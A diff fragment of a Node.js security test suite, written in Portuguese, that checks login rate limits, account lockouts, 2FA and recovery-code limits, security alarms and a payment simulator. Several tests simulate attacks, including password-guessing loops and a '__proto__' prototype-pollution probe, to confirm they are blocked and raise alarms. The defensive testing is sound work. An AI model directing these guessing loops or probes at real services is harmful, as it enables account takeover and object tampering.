+        for (let i = 0; i < 9; i += 1) last = await call('POST', '/api/auth/login', { ip, body: { email: 'alguem@exemplo.com', password: `chute${i}` } });
+        ok(last.status === 429, `status ${last.status}`);
+        await alertOf('forca_bruta', { ip });
+    });
+    await test('15 senhas erradas de IPs diferentes (botnet) → conta bloqueada e alarme', async () => {
+        for (let i = 0; i < 15; i += 1) await call('POST', '/api/auth/login', { body: { email: 'vitima@exemplo.com', password: `chute${i}` } });
+        await alertOf('conta_bloqueada', { email: 'vitima@exemplo.com' });
+    });
+    await test('Exportar a lista inteira de clientes → alarme "exportacao_clientes"', async () => {
+        const r = await call('GET', '/api/customers?limit=1000&page=1', { token: panelToken });
+        ok(r.status === 200, `status ${r.status}`);
+        await alertOf('exportacao_clientes');
+    });
+    await test('Logo com tipo "__proto__" → 400 (sem mexer no protótipo)', async () => {
+        const r = await call('POST', '/api/admin/settings/__proto__', { token: panelToken, body: {} });
+        ok(r.status === 400, `${r.status} ${JSON.stringify(r.data)}`);
+    });
+    await test('Painel lista os alarmes com contagem e IP de quem olha; cliente não vê', async () => {
+        const r = await call('GET', '/api/admin/security/alerts', { token: panelToken, ip: '203.0.113.77' });
+        ok(r.status === 200 && r.data.data.length > 0, `${r.status}`);
+        ok(r.data.viewerIp === '203.0.113.77', `viewerIp ${r.data.viewerIp}`);
+        const total = Object.values(r.data.counts).reduce((s, n) => s + n, 0);
+        ok(total > 0, 'contagem zerada');
+        ok((await call('GET', '/api/admin/security/alerts', { token: customerToken })).status === 403, 'cliente viu os alarmes');
+    });
+    await sleep(600);
+    await test('"Marcar todos como vistos" zera os não vistos (histórico continua)', async () => {
+        const ack = await call('POST', '/api/admin/security/alerts/ack', { token: panelToken, body: { all: true } });
+        ok(ack.status === 200, `${ack.status} ${JSON.stringify(ack.data)}`);
+        const r = await call('GET', '/api/admin/security/alerts', { token: panelToken });
+        const total = Object.values(r.data.counts).reduce((s, n) => s + n, 0);
+        ok(total === 0, `ainda há ${total} não vistos: ${JSON.stringify(r.data.counts)}`);
+        const hist = await call('GET', '/api/admin/security/alerts?status=todos', { token: panelToken });
+        ok(hist.data.data.length > 0, 'histórico vazio');
+    });
+
+    console.log('\n== 10b. Ataques lentos (limites de 24 h) ==');
+    await test('Recuperação: no máximo 5 códigos por conta por dia; o 6º pedido é ignorado e vira alarme', async () => {
+        const bob = await User.findOne({ email: 'bob.silva@exemplo.com' });
+        let lastHash = null;
+        for (let i = 1; i <= 6; i += 1) {
+            await User.updateOne({ _id: bob._id }, { $set: { resetCodeSentAt: null } }); // pula a espera de 60 s
+            const r = await call('POST', '/api/auth/recovery/request', { body: { email: bob.email, channel: 'email' } });
+            ok(r.status === 200, `pedido ${i}: ${r.status}`);
+            const u = await User.findById(bob._id).select('+resetCodeHash');
+            if (i <= 5) {
+                ok(u.resetCodeHash && u.resetCodeHash !== lastHash, `pedido ${i} não gerou código novo`);
+                lastHash = u.resetCodeHash;
+            } else {
+                ok(u.resetCodeHash === lastHash, 'o 6º pedido gerou código novo');
+            }
+        }
+        await alertOf('recuperacao_abuso', { userId: bob._id });
+    });
+    await test('2FA: 10 erros em 30 min bloqueiam; e 20 em 24 h bloqueiam mesmo depois da janela curta', async () => {
+        const { twoFactorLock } = need('middleware/security');
+        const email = 'lento@exemplo.com';
+        for (let i = 0; i < 10; i += 1) await twoFactorLock.fail(email);
+        ok((await twoFactorLock.remaining(email)) > 0, 'não bloqueou com 10');
+        const shortId = crypto.createHash('sha256').update(`bloqueio-2fa|${email}`).digest('hex');
+        await RateLimit.deleteOne({ _id: shortId }); // simula: passaram os 30 min
+        ok((await twoFactorLock.remaining(email)) === 0, 'continuou bloqueado sem motivo');
+        for (let i = 0; i < 10; i += 1) await twoFactorLock.fail(email);
+        await RateLimit.deleteOne({ _id: shortId }); // passaram mais 30 min
+        const left = await twoFactorLock.remaining(email);
+        ok(left > 3600, `bloqueio de 24 h não segurou (restam ${left} s)`);
+    });
+    await test('Admin com 2FA bloqueado no dia: nem o código CERTO passa (429)', async () => {
+        const { twoFactorLock } = need('middleware/security');
+        for (let i = 0; i < 20; i += 1) await twoFactorLock.fail(admin.email);
+        const shortId = crypto.createHash('sha256').update(`bloqueio-2fa|${admin.email}`).digest('hex');
+        await RateLimit.deleteOne({ _id: shortId });
+        const r = await call('POST', '/api/auth/login', { body: { email: admin.email, password: adminPw, panel: 'admin', code: await code() } });
+        ok(r.status === 429 && /hora/.test(r.data.message), `${r.status} ${JSON.stringify(r.data)}`);
+    });
+    await test('Emergência: "npm run create-admin" troca a senha, destrava a conta e avisa no painel', async () => {
+        const newPw = 'SenhaDoTerminal2026Z';
+        const run = spawnSync(process.execPath, [path.join(BACKEND, 'createAdmin.js'), admin.email], {
+            cwd: SCRATCH, encoding: 'utf8', timeout: 60000, env: { ...process.env, ADMIN_PASSWORD: newPw },
+        });
+        ok(run.status === 0, `saída ${run.status}: ${run.stderr || run.stdout}`);
+        const r = await call('POST', '/api/auth/login', { body: { email: admin.email, password: newPw, panel: 'admin', code: await code() } });
+        ok(r.status === 200 && r.data.data && r.data.data.token, `login depois de destravar: ${r.status} ${JSON.stringify(r.data)}`);
+        await alertOf('senha_admin_alterada', { ip: 'terminal' });
+    });
+
+    console.log('\n== 11. Simulador de PIX ==');
+    await test('Simulador recusa ligar com o gateway de verdade configurado', async () => {
+        const run = spawnSync(process.execPath, [path.join(BACKEND, 'dev', 'payment-simulator.js')], {
+            cwd: SCRATCH, encoding: 'utf8', timeout: 20000,
+            env: { ...process.env, NODE_ENV: 'development', ALPHAHUB_API_URL: 'https://alphahub-sub.online/api', MONGO_URI: 'mongodb://127.0.0.1:1/nao-conecta' },
+        });
+        ok(run.status === 1 && /DESLIGADO/.test(run.stderr), `saída ${run.status}: ${run.stderr}`);
+    });
+
+    // ---------- Resumo ----------
+    const failed = results.filter((r) => r[0] !== 'OK');
+    console.log(`\n${results.length - failed.length}/${results.length} testes passaram`);
+    failed.forEach((f) => console.log(`  ✘ ${f[1]}: ${f[2]}`));
+    server.close();
+    gateway.close();
+    await mongoose.disconnect();
+    await rs.stop();
+    process.chdir(os.tmpdir());
+    fs.rmSync(SCRATCH, { recursive: true, force: true });
+    process.exit(failed.length ? 1 : 0);
+})().catch((error) => {
+    console.error('Erro no teste:', error);
+    process.exit(2);
+});
